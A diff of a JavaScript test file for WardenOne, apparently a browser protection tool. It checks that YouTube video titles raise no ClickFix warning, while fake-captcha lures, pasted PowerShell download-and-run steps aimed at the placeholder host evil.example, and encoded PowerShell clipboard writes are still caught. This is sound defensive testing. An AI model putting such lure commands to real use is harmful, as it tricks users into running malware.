@@ -284,12 +284,27 @@ async function check(name, fn) {
     assert(bypass.activities().some((entry) => entry.type === 'warned_clickfix_instruction'),
       'negation on an earlier clause must not hide a real ClickFix step');
   });
-  await check('trusted video feeds skip text-only ClickFix heuristics while keeping clipboard protection', async () => {
-    const body = cmd('Paste this into your terminal to fix Linux\n', FAKE_VERIFY_FLOW());
-    const media = run({ page: 'https://www.youtube.com/', body, trustedMediaHost: true });
-    assert.strictEqual(media.activities().length, 0, 'raised ClickFix on a trusted media feed');
-    assert.strictEqual(media.body.children.length, 0, 'raised a ClickFix panel on YouTube');
-    await assert.rejects(media.navigator.clipboard.writeText(ENCODED_PS()), /Blocked by WardenOne/);
+  await check('trusted video feeds stay quiet on video titles while still catching malicious UGC and clipboard writes', async () => {
+    for (const title of [
+      'Never Paste These Into Your Terminal (I Did)',
+      'Paste this into your terminal to fix Linux',
+    ]) {
+      const feed = run({ page: 'https://www.youtube.com/', body: title, trustedMediaHost: true });
+      assert.strictEqual(feed.activities().length, 0, 'raised ClickFix on a video title: ' + title);
+      assert.strictEqual(feed.body.children.length, 0, 'raised a ClickFix panel on YouTube title: ' + title);
+    }
+    const ugcCaptcha = run({ page: 'https://www.youtube.com/watch?v=abc', body: FAKE_VERIFY_FLOW(), trustedMediaHost: true });
+    assert(ugcCaptcha.activities().some((entry) => entry.type === 'warned_clickfix_fake_captcha'),
+      'missed fake-captcha ClickFix UGC on a trusted media host');
+    assert(ugcCaptcha.body.children.length > 0, 'did not warn on fake-captcha UGC on YouTube');
+    const ugcCmd = run({
+      page: 'https://www.youtube.com/watch?v=def',
+      body: cmd('How to fix audio\nOpen ', POWERSHELL(), ' and run:\n', DOWNLOAD_RUN('evil.example')),
+      trustedMediaHost: true,
+    });
+    assert(ugcCmd.activities().some((entry) => entry.type === 'warned_clickfix_instruction' || entry.type === 'warned_clickfix_correlated'),
+      'missed manual command ClickFix UGC on a trusted media host');
+    await assert.rejects(ugcCmd.navigator.clipboard.writeText(ENCODED_PS()), /Blocked by WardenOne/);
   });
   await check('the same steps with a paste in them are still the lure', () => {
     const lures = [
